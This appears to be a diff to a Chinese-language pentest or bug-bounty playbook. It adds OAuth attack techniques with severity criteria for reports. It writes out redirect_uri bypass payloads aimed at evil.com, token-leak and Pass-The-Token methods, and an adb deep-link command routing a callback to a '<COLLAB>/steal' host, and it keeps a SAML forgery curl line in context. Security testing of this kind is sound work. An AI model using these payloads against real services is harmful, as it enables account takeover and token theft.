@@ -138,6 +138,50 @@ base64 -w0 /tmp/evil.xml > /tmp/evil.b64
 curl -sk -X POST "https://<TARGET>/saml/consume" --data-urlencode "SAMLResponse@/tmp/evil.b64" -c /tmp/jar -D - -o /dev/null
 ```
 
+### 补充：hunt-oauth 的可执行细节
+
+**`redirect_uri` 前缀匹配过 ≠ 浏览器会跳过去（本条决定报告是 Critical 还是 Low）**
+
+服务端只做 `startswith` 时，能过校验的串有一半浏览器根本不会解析到攻击者域：
+
+| 服务端前缀 | payload | 过校验 | 浏览器实际落到 | 可用 |
+|---|---|---|---|---|
+| `https://acme.example`（无斜杠） | `https://acme.example@evil.com/cb` | ✅ | **evil.com**（`@` 在 authority 段 = userinfo） | 是 |
+| `https://acme.example/`（带斜杠） | `https://acme.example/@evil.com/cb` | ✅ | acme.example（`@` 已在路径里） | 否 |
+| 子串匹配 | `https://acme.example.evil.com/cb` | ✅ | acme.example.evil.com | 是 |
+| 带斜杠 + 规范化 `..` | `https://acme.example/../../@evil.com/cb` | ✅ | acme.example（路径归一化） | 通常否 |
+| Chromium 特例 | `https://acme.example/\@evil.com/cb` | ✅ | 把 `\` 当 `/`，仍在 acme.example | 通常否 |
+
+规则：WHATWG 解析器**只在 authority 段（`://` 之后第一个 `/` 之前）**识别 userinfo，进了路径 `@` 就是普通字符；服务端的字符串前缀检查不建模这一点。**先确认浏览器真的跳到攻击者域，再谈拿 code。**
+
+**其余高命中绕过**：`#` 混淆 `https://evil.com#legit.com`、开放重定向链 `redirect_uri=https://legit.com/logout?next=https://evil.com`（白名单域上有 open redirect 就等于白名单失效）、参数污染 `?redirect_uri=<合法>&redirect_uri=<攻击者>`、编码斜杠 `legit.com%2F@evil.com`、路径穿越 `https://legit.com/oauth/callback/../../redirect?url=https://evil.com`、**IDN 同形字**（`https://oauth.šemrush.com` → punycode `xn--emrush-9jb.com`，可过只检查 ASCII 的校验）、**后缀混淆**（`slack.com.attacker.com`）。
+
+**`response_type` 互换**：只对 `code` 做了校验的端点强制 `response_type=token`；再配合 callback 页把 `location.hash` 送去 analytics / `postMessage` 给父窗（片段不进 Referer，但 JS 会读），token 就从 hash 里被搬走。
+
+**Pass-The-Token（社交登录接管里最常见的一类）**：信任方拿**攻击者签发/攻击者所属 app 的** token 调 `/me`，却不校验 `token.app_id` 是否属于自己 ⇒ 攻击者用自己被信任的 app 换出的 token 骗过 RP。检查点：`/me` 拿到的 `id/email` 是否与本地账号可绑定、`email_verified` 是否被尊重。
+
+**Referer 泄漏 access_token**：callback 页 URL 里带 `access_token=` 时，页面上任何第三方 GET（语言切换、埋点、外链图）都会把它写进 `Referer`：抓 callback 页的所有出站请求（`grep -E 'fetch\(|XMLHttpRequest|img\.src|script\.src'`），或直接带 `Referer: https://evil.com` 打一次。
+
+**token 端点不检查前置步骤**：跳过邮箱验证直接换票——`POST /oauth/token`，`grant_type=password` 用未验证账号，或 `grant_type=authorization_code` + 已捕获 code + `client_id`，拿到全权限 token 即成立（GitLab 型认证绕过）。
+
+**PKCE / nonce 的「部分强制」缺口**：不带 `code_challenge` 再走一遍授权，仍发 code ⇒ PKCE 没强制（legacy 客户端与移动端常被豁免）；`nonce` 若只在前端 JS 校验、或只在首次请求校验而 refresh 时不校验，都可重放。
+
+**移动端深链**：`adb shell am start -a android.intent.action.VIEW -d "target-app://push_notification_webview?url=https://<COLLAB>/steal"`，WebView 不校验 host 就能把 OAuth 回调搬到攻击者域。
+
+**判据口径**：只泄漏 `state` 或只拿到一个 302 = Low；必须**完成 code→token 交换并证明拿到受害者会话**才写 Critical。
+
+### 补充：offensive-oauth 的可执行细节
+
+**code 注入的反方向（本卡 §3.2 只写了「攻击者身份绑给受害者」，另一头同样成立）**：把**受害者**的授权 code 注入**攻击者自己的会话**回调 → 受害者的社交/联邦身份被绑进攻击者账号 → 之后攻击者用「登录受害者的第三方账号」路径进入。两个方向都测：谁的 code、谁的 session。
+
+**资源服务器把 `id_token` 当 `access_token` 收**：用登录拿到的 `id_token` 直接调业务 API，若通过（且 `aud`/`token_type` 不校验）就是「登录票据 = 数据票据」，一条 token 打通全部接口。
+
+**OAuth 2.1 基线即发现点**：还在给 `response_type=token`（implicit，token 直接进 URL 片段）或 `grant_type=password`（ROPC）发凭据的，本身就可以写成弱实现——片段里的 token 会被 callback 页的第三方请求带进 `Referer`/埋点。
+
+**alg 混淆是 OAuth → 后端的横移一步**：OIDC 的 `id_token` 若是 HS256 且密钥可猜/可泄露，直接伪造 `sub` 换身份（细节归 `jwt-abuse`，这里只负责发现票据形态）。
+
+**token 存放位置决定同一条洞的定级**：token 在 `localStorage`/`sessionStorage` ⇒ 任意 XSS 直接拿票（升链）；只有 `__Host-` + httpOnly cookie 才算抗 XSS 的形态。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给哪张卡 |
